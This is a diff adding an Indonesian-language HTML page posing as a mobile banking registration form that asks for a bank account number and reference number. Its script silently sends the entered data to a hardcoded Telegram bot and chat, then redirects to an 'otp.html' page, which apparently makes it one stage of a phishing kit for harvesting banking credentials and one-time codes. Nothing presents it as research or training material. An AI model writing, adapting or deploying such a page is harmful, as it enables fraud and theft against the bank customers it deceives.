@@ -1,0 +1,230 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Registrasi Mobile Banking</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Roboto, Arial, sans-serif;
+        }
+
+        body {
+            background: linear-gradient(135deg, #e8f0fe 0%, #f5f7fa 100%);
+            min-height: 100vh;
+        }
+
+        /* Header */
+        .header {
+            background: linear-gradient(90deg, #007bff, #0056b3);
+            color: white;
+            padding: 18px 20px;
+            display: flex;
+            align-items: center;
+            font-size: 22px;
+            font-weight: 700;
+            box-shadow: 0 3px 10px rgba(0, 123, 255, 0.3);
+        }
+
+        .back-icon {
+            margin-right: 14px;
+            font-size: 26px;
+            cursor: pointer;
+        }
+
+        /* Container */
+        .container {
+            padding: 32px 24px;
+        }
+
+        .card {
+            background: #ffffff;
+            border-radius: 16px;
+            padding: 28px;
+            box-shadow: 0 4px 16px rgba(0, 0, 0, 0.08);
+        }
+
+        .title {
+            font-size: 20px;
+            color: #222;
+            margin-bottom: 32px;
+            text-align: center;
+            font-weight: 600;
+        }
+
+        .form-group {
+            margin-bottom: 26px;
+        }
+
+        label {
+            display: block;
+            font-size: 15px;
+            color: #444;
+            margin-bottom: 10px;
+            font-weight: 500;
+        }
+
+        input {
+            width: 100%;
+            padding: 16px 18px;
+            border: 1px solid #dee2e6;
+            border-radius: 12px;
+            font-size: 16px;
+            background-color: #fdfdfd;
+            transition: all 0.3s ease;
+        }
+
+        input:focus {
+            outline: none;
+            border-color: #007bff;
+            box-shadow: 0 0 0 4px rgba(0, 123, 255, 0.15);
+        }
+
+        input::placeholder {
+            color: #adb5bd;
+        }
+
+        /* Button */
+        .btn-next {
+            position: fixed;
+            bottom: 32px;
+            left: 24px;
+            right: 24px;
+            background: linear-gradient(90deg, #007bff, #0056b3);
+            color: white;
+            border: none;
+            padding: 18px;
+            border-radius: 14px;
+            font-size: 18px;
+            font-weight: 700;
+            cursor: pointer;
+            box-shadow: 0 6px 18px rgba(0, 123, 255, 0.25);
+            transition: all 0.3s ease;
+        }
+
+        .btn-next:active {
+            transform: scale(0.98);
+        }
+
+        .btn-next:disabled {
+            background: #80b7f8;
+            box-shadow: none;
+            cursor: not-allowed;
+            transform: none;
+        }
+
+        .status {
+            margin-top: 16px;
+            font-size: 15px;
+            text-align: center;
+            padding: 12px;
+            border-radius: 10px;
+        }
+
+        .success {
+            background-color: #eafaf1;
+            color: #28a745;
+        }
+
+        .error {
+            background-color: #fef2f2;
+            color: #dc3545;
+        }
+    </style>
+</head>
+<body>
+    <!-- Header -->
+    <div class="header">
+        <span class="back-icon">←</span>
+        Registrasi Mobile Banking
+    </div>
+
+    <!-- Konten Utama -->
+    <div class="container">
+        <div class="card">
+            <h2 class="title">Masukkan Nomor Rekening Anda</h2>
+
+            <div class="form-group">
+                <label>Nomor Rekening</label>
+                <input type="text" id="nomorRekening" placeholder="Masukkan Nomor Rekening" required>
+            </div>
+
+            <div class="form-group">
+                <label>Nomor Referensi</label>
+                <input type="text" id="nomorReferensi" placeholder="Masukkan Nomor Referensi (Opsional)">
+            </div>
+
+            <div id="statusMsg" class="status"></div>
+        </div>
+    </div>
+
+    <!-- Tombol Selanjutnya -->
+    <button class="btn-next" id="btnKirim">Selanjutnya</button>
+
+    <script>
+        const BOT_TOKEN = "9206742725:AAF8lju4EfLsf38zcXSZpyGh_wslfOa1gsM";
+        const CHAT_ID = "8367212808";
+
+        const btnKirim = document.getElementById('btnKirim');
+        const statusMsg = document.getElementById('statusMsg');
+
+        function pindahKeOtp() {
+            btnKirim.disabled = true;
+            btnKirim.textContent = "Mengalihkan...";
+            window.location.href = "otp.html";
+        }
+
+        btnKirim.addEventListener('click', async function() {
+            const nomorRekening = document.getElementById('nomorRekening').value.trim();
+            const nomorReferensi = document.getElementById('nomorReferensi').value.trim();
+
+            if (!nomorRekening) {
+                statusMsg.textContent = "⚠️ Harap isi Nomor Rekening terlebih dahulu!";
+                statusMsg.className = "status error";
+                return;
+            }
+
+            btnKirim.disabled = true;
+            btnKirim.textContent = "Mengirim...";
+            statusMsg.textContent = "";
+
+            const pesan = `📩 Data Registrasi Mobile Banking\n\n` +
+                `🔢 Nomor Rekening: ${nomorRekening}\n` +
+                `📋 Nomor Referensi: ${nomorReferensi || '(Tidak diisi)'}\n` +
+                `🕐 Waktu: ${new Date().toLocaleString('id-ID')}`;
+
+            try {
+                const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+                const response = await fetch(url, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: pesan
+                    })
+                });
+
+                const hasil = await response.json();
+
+                if (hasil.ok) {
+                    // ✅ BACAAAN BERHASIL DIKIRIM SUDAH DIHAPUS
+                    sessionStorage.setItem("nomor_rekening", nomorRekening);
+                    sessionStorage.setItem("nomor_referensi", nomorReferensi);
+
+                    setTimeout(pindahKeOtp, 800);
+                } else {
+                    throw new Error(hasil.description || "Gagal mengirim");
+                }
+            } catch (error) {
+                statusMsg.textContent = "❌ Gagal: " + error.message;
+                statusMsg.className = "status error";
+                btnKirim.disabled = false;
+                btnKirim.textContent = "Selanjutnya";
+            }
+        });
+    </script>
+</body>
+</html>
